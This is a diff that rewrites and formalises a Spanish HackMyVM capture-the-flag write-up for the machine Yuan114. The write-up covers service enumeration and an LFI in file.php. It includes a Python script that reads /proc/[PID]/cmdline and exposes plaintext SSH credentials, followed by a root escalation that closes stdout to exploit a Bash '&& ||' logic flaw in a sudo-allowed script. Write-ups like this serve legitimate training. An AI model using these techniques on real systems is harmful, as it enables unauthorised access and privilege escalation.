@@ -1,16 +1,13 @@
----
-tags:
-  - HackMyVm
-  - Writeup
-tipo: writeup
-plataforma: HackMyVm
-creador: LingMj
-dificultad: Fácil
-so: Linux
-estado: Completada
----
----
+## Resumen ejecutivo
+
+La máquina expone dos servicios: SSH en el puerto 22 (OpenSSH 8.4p1 sobre Debian) y un servidor web Apache 2.4.62 en el puerto 80. Al acceder al sitio web se muestra un mensaje en chino y, mediante un descubrimiento de archivos y directorios con `gobuster`, se localiza `file.php`, que responde con un código de estado 500. Fuzzeando parámetros sobre este archivo se identifica el parámetro `file`, el cual habilita una vulnerabilidad de inclusión local de archivos (LFI) que permite leer rutas internas del sistema. Aprovechando esta LFI para consultar `/proc/[PID]/cmdline`, se construye un script en Python que enumera los procesos en ejecución, descubriendo en la línea de comandos de uno de ellos las credenciales en texto claro `welcome:6WXqj9Vc2tdXQ3TN0z54`, que permiten iniciar sesión vía SSH como el usuario `welcome`. En la post-explotación, `sudo -l` revela permisos NOPASSWD sobre `/opt/read.sh` y `/opt/short.sh`; este último simula un juego que exige adivinar un número aleatorio para obtener una shell, pero contiene un fallo de lógica al encadenar los operadores `&&` y `||`, de forma que cualquier fallo en el comando `echo` deriva en la ejecución de `bash -i` sin importar si la adivinanza fue correcta. La escalada de privilegios se logra forzando ese fallo: al invocar el script con `sudo /opt/short.sh >&-`, se cierra el descriptor de salida estándar, lo que provoca que `echo` falle y se obtenga una shell como root (ajustando después los descriptores con `exec 1>&0 2>&0` para poder interactuar con la sesión). Por la sencillez de la cadena de explotación —una LFI directa, enumeración de procesos sin cifrado de credenciales y un error de lógica trivial en Bash— la máquina está catalogada con un nivel de dificultad fácil.
+
+| Creador | Nombre de la máquina | Dificultad | Plataforma |
+| --- | --- | --- | --- |
+| LingMj | Yuan114 | Fácil | HackMyVM |
+
 ## Hosts discovery (descubrimiento de hosts)
+
 ```bash
 ❯ nmap -sn 192.168.0.0/24 | grep "Nmap scan"          
 Nmap scan report for 192.168.0.1
@@ -18,8 +15,8 @@ Nmap scan report for 114 (192.168.0.122)
 Nmap scan report for navi (192.168.0.131)
 ```
 
----
 ## Enumeración
+
 ```bash
 # Nmap 7.99 scan initiated Tue May 19 05:05:12 2026 as: /usr/lib/nmap/nmap -p 22,80 -sCV -sS -Pn -vvv -oN nmap.txt -oX nmap.xml 192.168.0.122
 Nmap scan report for 114 (192.168.0.122)
@@ -48,30 +45,37 @@ Service detection performed. Please report any incorrect results at https://nmap
 ```
 
 | Vector | Servicio (Puerto) | Versión             | Qué permite                          | Qué intentar        | Notas |
-| ------ | ----------------- | ------------------- | ------------------------------------ | ------------------- | ----- |
-| 1      | ssh (22)          | OpenSSH 8.4p1       | Acceso autentificado a la maquina    | Buscar credenciales |       |
-| 2      | http (80)         | Apache httpd 2.4.62 | Gran abanico de vulnerabilidades web |                     |       |
+| ------ | ----------------- | ------------------- | ------------------------------------- | -------------------- | ----- |
+| 1      | ssh (22)          | OpenSSH 8.4p1       | Acceso autenticado a la máquina      | Buscar credenciales |       |
+| 2      | http (80)         | Apache httpd 2.4.62 | Gran abanico de vulnerabilidades web  |                      |       |
 
-### http 
-Al acceder a la web alojada en el puerto 80 podemos ver lo siguiente
-![[Pasted image 20260519101649.png]]
-El mensaje en chino dice lo siguiente `Cuanta más gente conozco, más me encantan los perros
+### HTTP
 
-Al hacer un descubrimiento de archivo y directorios con gobuster me topo con los siguiente archivos:
+Al acceder al servicio web alojado en el puerto 80, se observa el siguiente contenido:
+
+![](imagenes/1.png)
+
+El mensaje en chino traducido dice lo siguiente: «Cuanta más gente conozco, más me encantan los perros».
+
+Al realizar un descubrimiento de archivos y directorios con gobuster, se identifican los siguientes archivos:
+
 ```
 index.html     [Status: 200, Size: 615, Words: 177, Lines: 27, Duration: 1ms]
 file.php       [Status: 500, Size: 0, Words: 1, Lines: 1, Duration: 5ms]
 ```
-Tenemos un archivo `file.php` con un código de estado **500**. Este error indica que el servidor encontró una condición inesperada al momento de intentar procesar el archivo PHP que le impide completar la solicitud, pero en si el archivo existe
 
-Luego de probar un par de cosas mas decido fuzzear parametro en el archivo `file.php`. Fue de esta forma como se pudo determinar un parametro `file` el cual nos permite leer archivos internos del sistema
+Se identifica un archivo `file.php` con un código de estado **500**. Este error indica que el servidor encontró una condición inesperada al intentar procesar el archivo PHP, lo que le impide completar la solicitud; sin embargo, esto confirma que el archivo existe.
+
+Luego de probar algunas opciones adicionales, se decide fuzzear parámetros en el archivo `file.php`. De esta forma se logra identificar el parámetro `file`, el cual permite leer archivos internos del sistema (Local File Inclusion).
+
 ```
 file           [Status: 200, Size: 1394, Words: 13, Lines: 27, Duration: 15ms]
 ```
 
----
 ## Explotación
-Después de probar muchas cosas recurrí al video de [Miguel A.](https://www.youtube.com/watch?v=V7uWnP88kw4&t=205s) en YouTube resolviendo la maquina, fue así como descubrir que se puede enumerar los procesos del sistema usando `/proc/[PID]/cmdline` y que esa era la ruta a seguir, por lo que construí un script en python para poder enumerar los proceso
+
+Después de probar varias alternativas sin éxito, se recurrió al video de [Miguel A.](https://www.youtube.com/watch?v=V7uWnP88kw4&t=205s) en YouTube, donde se resuelve esta máquina. Allí se descubrió que es posible enumerar los procesos del sistema a través de la ruta `/proc/[PID]/cmdline`, por lo que se construyó un script en Python para automatizar la enumeración de procesos:
+
 ```python
 #!/usr/bin/python3
 import requests
@@ -84,13 +88,15 @@ for i in range(0, 10000):
         print(f"[+] Command line: {peticion.text}")
 ```
 
-Es de esta forma como podemos ver esto
+De esta forma se obtiene el siguiente resultado:
+
 ```bash
 [+] PID 333 is valid
 [+] Command line: service --user welcome --password 6WXqj9Vc2tdXQ3TN0z54 --host localhost --port 8080infinity
 ```
 
-Ya con credenciales podemos acceder a la maquina a travez de ssh 
+Con estas credenciales se logra acceder a la máquina a través de SSH:
+
 ```
 welcome@114:~$ whoami ; hostname ; hostname -I
 welcome
@@ -98,15 +104,17 @@ welcome
 192.168.0.122 
 ```
 
----
 ## Post Explotación
-Al usar el comando `sudo -l` podemos ver que tenemos permisos para ejecutar los siguiente scripts como root
+
+Al ejecutar el comando `sudo -l`, se observa que el usuario tiene permisos para ejecutar los siguientes scripts como root:
+
 ```
 (ALL) NOPASSWD: /opt/read.sh
 (ALL) NOPASSWD: /opt/short.sh
 ```
 
-El archivo critico aqui es `/opt/short.sh`, al leerlo vemos lo siguiente:
+El archivo crítico aquí es `/opt/short.sh`; al leerlo se observa lo siguiente:
+
 ```bash
 #!/bin/bash
 
@@ -124,18 +132,21 @@ EOF
 
 [ "$1" != "$My_guess" ] && echo "Nop" || bash -i
 ```
-Este script intenta ser un juego donde debes adivinar un número aleatorio (`$My_guess`) para obtener una shell (`bash -i`).
+
+Este script simula un juego en el que se debe adivinar un número aleatorio (`$My_guess`) para obtener una shell (`bash -i`).
 
 El script se vuelve **crítico** por un fallo de lógica al encadenar los operadores `&&` y `||`. En Bash, la estructura `A && B || C` no es un `if/else` real. Si el comando `B` (`echo "Nop"`) falla por cualquier motivo, el intérprete ejecutará automáticamente `C` (`bash -i`), **sin importar si la adivinanza (`A`) fue correcta o no**.
 
----
 ## Escalada de privilegios
-Este script se puede explotar cerrando el comando `echo` usando `>&-` como parametro, esta secuencia lo que hace es cerrar el descriptor de archivos pasando así a la ejecución del comando `bash -i`
+
+Este script puede explotarse cerrando el descriptor de salida estándar del comando `echo` mediante `>&-`; esta secuencia hace que `echo` falle, lo que provoca la ejecución del comando `bash -i`:
+
 ```bash
 welcome@114:~$ sudo /opt/short.sh >&-
 ```
 
-Ya con eso tenemos la sesión como root, pero ahora al escribir un comando da error, para solucionarlo hay que ejecutar lo siguiente `exec 1>&0 2>&0`
+Con esto se obtiene una sesión como root; sin embargo, al intentar ejecutar cualquier comando se produce un error. Para solucionarlo es necesario ejecutar `exec 1>&0 2>&0`:
+
 ```
 root@114:/home/welcome# id
 id: write error: Bad file descriptor
@@ -143,4 +154,3 @@ root@114:/home/welcome# exec 1>&0 2>&0
 root@114:/home/welcome# id
 uid=0(root) gid=0(root) groups=0(root)
 ```
-
